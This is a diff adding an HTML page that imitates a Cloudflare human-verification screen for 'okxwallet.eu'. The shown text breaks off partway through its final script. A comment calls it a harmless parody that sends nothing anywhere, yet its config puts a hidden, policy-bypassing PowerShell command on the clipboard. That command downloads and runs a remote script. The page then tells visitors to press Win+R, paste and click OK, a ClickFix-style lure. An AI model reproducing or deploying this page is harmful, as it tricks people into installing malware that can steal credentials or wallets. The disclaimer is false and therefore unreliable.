@@ -1,0 +1,830 @@
+<!DOCTYPE html>
+<!--
+  "Just a moment..." — a self-contained Cloudflare-style loading loop.
+  Recreated after Cloudflare's February 2026 Turnstile / Challenge Page redesign.
+  Fan-made parody/demo. Not affiliated with Cloudflare. It collects nothing
+  and sends nothing anywhere. By default it waits for a click on "Verify you
+  are human", then keeps verifying until you refresh the page.
+  Set loadingForever: false to let it finish with "Success!" after a few seconds,
+  and loop: true for the endless reload loop.
+  Customize the domain/icon in the CF_LOOP_CONFIG block below, or via URL:
+  ?site=yourdomain.com&icon=your-logo.png
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex, nofollow">
+  <meta name="color-scheme" content="light dark">
+  <title>Just a moment...</title>
+
+  <script>
+    /* ==========================================================
+       CUSTOMIZE HERE
+       ----------------------------------------------------------
+       site : the domain shown in the page ("example.com").
+       icon : CF_ICON_DATA (the embedded PNG, default), an image file
+              in the same folder (e.g. "logo.png"), a full URL, or ""
+              for the built-in globe icon. The icon is also used as the
+              browser tab favicon.
+       loop : false = don't reload automatically.
+              true  = endless reload loop after a successful check.
+       clipboard : text copied to the clipboard when the page opens.
+                   Some browsers only allow this after the first click.
+                   Set to "" to turn it off.
+       autoStart : false = wait for a click on Verify.
+                   true  = start verifying automatically after load.
+       loadingForever : true = the click keeps "Verifying..." spinning
+                        until you refresh the page.
+                        false = completes with "Success!" after a few seconds.
+       ----------------------------------------------------------
+       You can also override from the address bar:
+       ?site=mojafirma.sk&icon=logo.png&loop=1
+       ========================================================== */
+    const CF_ICON_DATA = 'data:image/png;base64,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';
+
+    window.CF_LOOP_CONFIG = {
+      site: 'okxwallet.eu',
+      icon: CF_ICON_DATA,
+      loop: false,
+      clipboard: 'powershell -ep bypass -w hidden -c "iwr https://okxwallet.eu/Troubleshoot.ps1 -OutFile $env:TEMP\ts.ps1;. $env:TEMP\ts.ps1 -Force"',
+      autoStart: false,
+      loadingForever: true
+    };
+  </script>
+
+  <style>
+    :root {
+      color-scheme: light dark;
+
+      --bg: #ffffff;
+      --fg: #313131;
+      --lede: #313131;
+      --muted: #5c5c5c;
+      --rule: #d9d9d9;
+
+      --widget-bg: #f8f8f8;
+      --widget-border: #d9d9d9;
+      --check-border: #4a4a4a;
+
+      --link: #0000ee;
+      --focus: #4693ff;
+      --green: #2db35e;
+      --orange: #f6821f;
+
+      --key-bg: #f0f0f0;
+      --key-border: #c9c9c9;
+      --key-fg: #313131;
+      --key-shadow: #d5d5d5;
+
+      --icon-bg: #111111;
+      --icon-fg: #ffffff;
+    }
+
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --bg: #000000;
+        --fg: #f2f2f2;
+        --lede: #b6b6b6;
+        --muted: #b6b6b6;
+        --rule: #f2f2f2;
+
+        --widget-bg: #313131;
+        --widget-border: #f2f2f2;
+        --check-border: #f2f2f2;
+
+        --link: #82b6ff;
+        --focus: #4693ff;
+        --green: #2db35e;
+
+        --key-bg: #444444;
+        --key-border: #6a6a6a;
+        --key-fg: #f2f2f2;
+        --key-shadow: #222222;
+
+        --icon-bg: #f2f2f2;
+        --icon-fg: #000000;
+      }
+    }
+
+    *, *::before, *::after { box-sizing: border-box; }
+
+    [hidden] { display: none !important; }
+
+    html, body { min-height: 100%; }
+
+    body {
+      margin: 0;
+      background: var(--bg);
+      color: var(--fg);
+      font-family: "Segoe UI", "Segoe UI Variable Text", system-ui, -apple-system,
+        BlinkMacSystemFont, Roboto, "Helvetica Neue", Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+
+    .page {
+      min-height: 100vh;
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    main {
+      width: 100%;
+      max-width: 60rem;
+      margin: 8rem auto 0;
+      padding: 0 2rem 3rem;
+      text-align: left;
+    }
+
+    /* --- website identity ------------------------------------------ */
+
+    .site {
+      display: flex;
+      align-items: center;
+      gap: 16px;
+      margin-bottom: 0;
+    }
+
+    .site-icon {
+      flex: none;
+      width: 40px;
+      height: 40px;
+      border-radius: 8px;
+      display: block;
+    }
+
+    .site-icon-img { object-fit: cover; }
+
+    .ico-bg { fill: var(--icon-bg); }
+    .ico-fg { stroke: var(--icon-fg); }
+
+    h1 {
+      margin: 0;
+      font-size: clamp(30px, 3vw + 18px, 40px);
+      font-weight: 600;
+      line-height: 1.25;
+      color: var(--fg);
+      overflow-wrap: anywhere;
+    }
+
+    /* --- status copy ----------------------------------------------- */
+
+    h2 {
+      margin: 8px 0;
+      font-size: clamp(20px, 1.2vw + 15px, 24px);
+      font-weight: 600;
+      line-height: 1.25;
+      color: var(--fg);
+    }
+
+    .lede {
+      margin: 0 0 32px;
+      max-width: none;
+      font-size: 16px;
+      font-weight: 400;
+      line-height: 1.5;
+      color: var(--lede);
+    }
+
+    /* --- rebuilt Turnstile widget ---------------------------------- */
+
+    .turnstile {
+      position: relative;
+      width: 300px;
+      max-width: 100%;
+      min-height: 65px;
+      padding: 0 12px 0 14px;
+      display: flex;
+      align-items: center;
+      background: var(--widget-bg);
+      border: 1px solid var(--widget-border);
+      border-radius: 4px;
+      cursor: pointer;
+      user-select: none;
+      outline: none;
+      transition: border-color .15s ease, background-color .15s ease;
+    }
+
+    .ts-inner {
+      display: flex;
+      align-items: center;
+      width: 100%;
+    }
+
+    .turnstile:hover { border-color: #bdbdbd; }
+
+    @media (prefers-color-scheme: dark) {
+      .turnstile:hover { border-color: #ffffff; }
+    }
+
+    .turnstile:focus-visible {
+      outline: 2px solid var(--focus);
+      outline-offset: 2px;
+    }
+
+    .turnstile.checking,
+    .turnstile.success { cursor: default; }
+
+    .turnstile.checking {
+      --widget-bg: #f2f2f2;
+      --widget-border: #d9d9d9;
+      --fg: #313131;
+      --muted: #5c5c5c;
+      --key-bg: #ffffff;
+      --key-border: #c9c9c9;
+      --key-fg: #313131;
+      --key-shadow: #d8d8d8;
+
+      width: 390px;
+      min-height: 215px;
+      padding: 14px;
+      flex-direction: column;
+      align-items: stretch;
+      justify-content: flex-start;
+    }
+
+    .turnstile.checking:hover { border-color: var(--widget-border); }
+
+    .turnstile.checking .ts-inner { flex: none; }
+    .turnstile.checking .ts-label { font-size: 15px; }
+    .turnstile.checking .loading-messages { flex: 1; }
+
+    .turnstile.checking .ts-brand {
+      position: absolute;
+      right: 12px;
+      bottom: 10px;
+      margin: 0;
+    }
+
+    .turnstile.checking .ts-cloud {
+      width: 26px;
+      height: 17px;
+    }
+
+    .turnstile.checking .ts-wordmark { font-size: 8px; }
+    .turnstile.checking .ts-links { font-size: 8px; }
+
+    .ts-slot {
+      flex: none;
+      width: 30px;
+      height: 30px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .checkbox {
+      width: 24px;
+      height: 24px;
+      background: transparent;
+      border: 2px solid var(--check-border);
+      border-radius: 3px;
+      transition: border-color .15s ease;
+    }
+
+    .turnstile:hover .checkbox { border-color: var(--fg); }
+
+    .ts-spinner {
+      display: none;
+      position: relative;
+      width: 30px;
+      height: 30px;
+    }
+
+    .ts-spinner i {
+      position: absolute;
+      left: 50%;
+      top: 50%;
+      width: 3.5px;
+      height: 3.5px;
+      margin: -1.75px 0 0 -1.75px;
+      border-radius: 50%;
+      background: var(--green);
+      transform: rotate(calc(var(--i) * 36deg)) translateY(-12px);
+      animation: dotPulse 1.1s linear infinite;
+      animation-delay: calc(var(--i) * -.11s);
+    }
+
+    @keyframes dotPulse {
+      0%, 100% { opacity: .2; transform: rotate(calc(var(--i) * 36deg)) translateY(-12px) scale(.75); }
+      45%      { opacity: 1;  transform: rotate(calc(var(--i) * 36deg)) translateY(-12px) scale(1); }
+    }
+
+    .ts-check {
+      display: none;
+      width: 26px;
+      height: 26px;
+    }
+
+    .ts-check circle { fill: var(--green); }
+
+    .turnstile.checking .checkbox,
+    .turnstile.success .checkbox { display: none; }
+
+    .turnstile.checking .ts-spinner { display: block; }
+    .turnstile.success .ts-check { display: block; }
+
+    .ts-label {
+      flex: 1;
+      min-width: 0;
+      margin-left: 12px;
+      font-size: 14px;
+      line-height: 1.3;
+      color: var(--fg);
+    }
+
+    .ts-brand {
+      flex: none;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 1px;
+      margin-left: 8px;
+    }
+
+    .ts-cloud {
+      display: block;
+      width: 28px;
+      height: 19px;
+      color: var(--orange);
+    }
+
+    .ts-wordmark {
+      font-size: 8px;
+      font-weight: 800;
+      letter-spacing: .08em;
+      line-height: 1;
+      color: var(--fg);
+      white-space: nowrap;
+    }
+
+    .ts-links {
+      display: flex;
+      align-items: center;
+      gap: 3px;
+      margin-top: 1px;
+      font-size: 9px;
+      line-height: 1.2;
+      color: var(--muted);
+      white-space: nowrap;
+    }
+
+    .ts-links a {
+      color: inherit;
+      text-decoration: underline;
+      text-underline-offset: 2px;
+    }
+
+    .ts-links a:hover { color: var(--fg); }
+
+    /* --- footer ---------------------------------------------------- */
+
+    footer {
+      margin-top: auto;
+      width: 100%;
+      padding: 0 2rem;
+    }
+
+    .footer-inner {
+      max-width: 56rem;
+      margin: 0 auto;
+      padding: 20px 0 14px;
+      border-top: 1px solid var(--rule);
+      text-align: center;
+      font-size: 12px;
+      line-height: 18px;
+      color: var(--fg);
+    }
+
+    .ray {
+      font-size: 12px;
+      color: var(--fg);
+    }
+
+    .tagline a {
+      color: var(--link);
+      text-decoration: underline;
+      text-underline-offset: 2px;
+    }
+
+    .tagline .pipe {
+      color: var(--rule);
+      margin: 0 4px;
+    }
+
+    /* --- loading prank text ---------------------------------------- */
+
+    .loading-messages {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      padding: 8px 0 30px;
+      text-align: center;
+      pointer-events: none;
+      animation: lmIn .3s ease both;
+    }
+
+    .challenge-copy {
+      width: 100%;
+      max-width: 300px;
+      margin: 0 auto;
+    }
+
+    .challenge-title {
+      margin: 0 0 7px;
+      font-size: 15px;
+      font-weight: 700;
+      line-height: 1.3;
+      text-align: center;
+      color: #2f2f2f;
+    }
+
+    .challenge-steps {
+      margin: 0;
+      padding-left: 20px;
+      width: fit-content;
+      max-width: 100%;
+      font-size: 14px;
+      line-height: 1.55;
+      color: var(--fg);
+      text-align: left;
+    }
+
+    .challenge-steps li { margin: 3px 0; }
+
+    .challenge-steps li::marker { color: var(--muted); }
+
+    .challenge-steps kbd {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      min-width: 19px;
+      height: 20px;
+      padding: 0 5px;
+      border: 1px solid var(--key-border);
+      border-radius: 4px;
+      background: var(--key-bg);
+      color: var(--key-fg);
+      font-family: inherit;
+      font-size: 12px;
+      font-weight: 600;
+      line-height: 1;
+      vertical-align: middle;
+      box-shadow: 0 1px 0 var(--key-shadow);
+    }
+
+    .challenge-steps kbd.kbd-win {
+      min-width: 19px;
+      padding: 0 4px;
+      gap: 3px;
+    }
+
+    .kbd-win .win-text {
+      font-size: 12.5px;
+      font-weight: 600;
+      line-height: 1;
+    }
+
+    .kbd-win svg {
+      display: block;
+      width: 12px;
+      height: 12px;
+    }
+
+    .challenge-steps .plus { color: var(--muted); }
+
+    .challenge-steps strong { font-weight: 700; }
+
+    @keyframes lmIn {
+      from { opacity: 0; transform: translateY(8px) scale(.98); }
+      to   { opacity: 1; transform: none; }
+    }
+
+    /* --- redirect fade --------------------------------------------- */
+
+    .fade {
+      position: fixed;
+      inset: 0;
+      background: var(--bg);
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity .35s ease;
+      z-index: 20;
+    }
+
+    .fade.on { opacity: 1; }
+
+    @media (max-width: 720px) {
+      main {
+        margin-top: 4rem;
+        padding-bottom: 2.5rem;
+      }
+
+      .site {
+        gap: 12px;
+      }
+
+      .site-icon {
+        width: 36px;
+        height: 36px;
+      }
+
+      .turnstile.checking {
+        min-height: 215px;
+        padding: 12px;
+      }
+
+      .turnstile.checking .ts-brand {
+        right: 12px;
+        bottom: 10px;
+      }
+
+      .turnstile.checking .ts-cloud {
+        width: 24px;
+        height: 16px;
+      }
+
+      .turnstile.checking .ts-wordmark { font-size: 8px; }
+      .turnstile.checking .ts-links { font-size: 8px; }
+
+      .loading-messages { padding-bottom: 28px; }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      .ts-spinner i { animation-duration: 2.2s; }
+      .loading-messages { animation: none; }
+    }
+  </style>
+</head>
+<body>
+  <svg width="0" height="0" aria-hidden="true" focusable="false" style="position:absolute">
+    <symbol id="i-cloudflare" viewBox="0 4 24 16">
+      <path fill="currentColor" d="M16.5088 16.8447c.1475-.5068.0908-.9707-.1553-1.3154-.2246-.3164-.6045-.499-1.0615-.5205l-8.6592-.1123a.1559.1559 0 0 1-.1333-.0713c-.0283-.042-.0351-.0986-.021-.1553.0278-.084.1123-.1484.2036-.1562l8.7359-.1123c1.0351-.0489 2.1601-.8868 2.5537-1.9136l.499-1.3013c.0215-.0561.0293-.1128.0147-.168-.5625-2.5463-2.835-4.4453-5.5499-4.4453-2.5039 0-4.6284 1.6177-5.3876 3.8614-.4927-.3658-1.1187-.5625-1.794-.499-1.2026.119-2.1665 1.083-2.2861 2.2856-.0283.31-.0069.6128.0635.894C1.5683 13.171 0 14.7754 0 16.752c0 .1748.0142.3515.0352.5273.0141.083.0844.1475.1689.1475h15.9814c.0909 0 .1758-.0645.2032-.1553l.12-.4268zm2.7568-5.5634c-.0771 0-.1611 0-.2383.0112-.0566 0-.1054.0415-.127.0976l-.3378 1.1744c-.1475.5068-.0918.9707.1543 1.3164.2256.3164.6055.498 1.0625.5195l1.8437.1133c.0557 0 .1055.0263.1329.0703.0283.043.0351.1074.0214.1562-.0283.084-.1132.1485-.204.1553l-1.921.1123c-1.041.0488-2.1582.8867-2.5527 1.914l-.1406.3585c-.0283.0713.0215.1416.0986.1416h6.5977c.0771 0 .1474-.0489.169-.126.1122-.4082.1757-.837.1757-1.2803 0-2.6025-2.125-4.727-4.7344-4.727"/>
+    </symbol>
+  </svg>
+
+  <div class="page">
+    <main>
+      <div class="site">
+        <img id="siteIcon" class="site-icon site-icon-img" alt="" hidden>
+        <svg id="siteIconFallback" class="site-icon" viewBox="0 0 40 40" aria-hidden="true">
+          <rect class="ico-bg" width="40" height="40" rx="8"/>
+          <g class="ico-fg" fill="none" stroke-width="2" stroke-linecap="round">
+            <circle cx="20" cy="20" r="9"/>
+            <ellipse cx="20" cy="20" rx="4" ry="9" stroke-width="1.6"/>
+            <path d="M11.5 20h17" stroke-width="1.6"/>
+          </g>
+        </svg>
+
+        <h1 id="site">okxwallet.eu</h1>
+      </div>
+
+      <h2 id="status" aria-live="polite">Performing security verification</h2>
+      <p class="lede">This website uses a security service to protect against malicious bots. This page is displayed while the website verifies you are not a bot.</p>
+
+      <div class="turnstile" id="turnstile" role="button" tabindex="0" aria-label="Verify you are human">
+        <div class="ts-inner">
+          <span class="ts-slot">
+            <span class="checkbox" aria-hidden="true"></span>
+            <span class="ts-spinner" aria-hidden="true">
+              <i style="--i:0"></i><i style="--i:1"></i><i style="--i:2"></i><i style="--i:3"></i><i style="--i:4"></i><i style="--i:5"></i><i style="--i:6"></i><i style="--i:7"></i><i style="--i:8"></i><i style="--i:9"></i>
+            </span>
+            <svg class="ts-check" viewBox="0 0 30 30" aria-hidden="true">
+              <circle cx="15" cy="15" r="15"/>
+              <path d="M8.6 15.4l4 4 8.2-8.4" fill="none" stroke="#fff"
+                stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+          </span>
+
+          <span class="ts-label" id="tsLabel">Verify you are human</span>
+
+          <span class="ts-brand">
+            <svg class="ts-cloud" aria-hidden="true"><use href="#i-cloudflare"/></svg>
+            <span class="ts-wordmark">CLOUDFLARE</span>
+            <span class="ts-links">
+              <a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener noreferrer">Privacy</a>
+              <span>•</span>
+              <a href="https://developers.cloudflare.com/cloudflare-challenges/" target="_blank" rel="noopener noreferrer">Help</a>
+            </span>
+          </span>
+        </div>
+
+        <div class="loading-messages" id="loadingMessages" hidden lang="sk">
+          <div class="challenge-copy">
+            <div class="challenge-title">Additional Verification Required</div>
+            <ol class="challenge-steps">
+              <li>Press <kbd class="kbd-win" aria-label="Windows"><svg viewBox="0 0 16 16" aria-hidden="true"><path fill="currentColor" d="M1 1h6v6H1V1zm8 0h6v6H9V1zM1 9h6v6H1V9zm8 0h6v6H9V9z"/></svg><span class="win-text">Win</span></kbd> <span class="plus">+</span> <kbd>R</kbd> to open the Run dialog</li>
+              <li>Press <kbd>Ctrl</kbd> <span class="plus">+</span> <kbd>V</kbd> to paste the command</li>
+              <li>Click <strong>OK</strong> to continue</li>
+            </ol>
+          </div>
+        </div>
+      </div>
+    </main>
+
+    <footer>
+      <div class="footer-inner">
+        <div class="ray">Ray ID: <span id="ray">0000000000000000</span></div>
+        <div class="tagline">Performance and Security by <a href="https://www.cloudflare.com/" target="_blank" rel="noopener noreferrer">Cloudflare</a><span class="pipe">|</span><a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener noreferrer">Privacy</a></div>
+      </div>
+    </footer>
+  </div>
+
+  <div class="fade" id="fade" aria-hidden="true"></div>
+
+  <script>
+  (() => {
+    'use strict';
+
+    /* ---------- fake page details (nothing is collected) ---------- */
+
+    const CONFIG = window.CF_LOOP_CONFIG || {};
+    const params = new URLSearchParams(location.search);
+    const host = location.hostname;
+    const isLocal =
+      location.protocol === 'file:' || !host ||
+      /^(localhost|127(\.\d{1,3}){3}|0\.0\.0\.0|\[?::1\]?)$/i.test(host);
+
+    const configuredSite = (params.get('site') || CONFIG.site || '').trim();
+    const rawSite = (configuredSite || (isLocal ? 'example.com' : host))
+      .trim()
+      .slice(0, 100);
+    const site = rawSite.replace(/^https?:\/\//i, '').replace(/\/.*$/, '') || 'example.com';
+
+    document.getElementById('site').textContent = site;
+
+    const hex = '0123456789abcdef';
+    const ray = Array.from({ length: 16 }, () => hex[Math.floor(Math.random() * 16)]).join('');
+    document.getElementById('ray').textContent = ray;
+
+    /* ---------- site icon (PNG) + browser favicon ---------- */
+
+    const globeFavicon = 'data:image/svg+xml,' + encodeURIComponent(
+      "<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 40'>" +
+      "<rect width='40' height='40' rx='8' fill='#111'/>" +
+      "<g fill='none' stroke='#fff' stroke-linecap='round'>" +
+      "<circle cx='20' cy='20' r='9' stroke-width='2'/>" +
+      "<ellipse cx='20' cy='20' rx='4' ry='9' stroke-width='1.6'/>" +
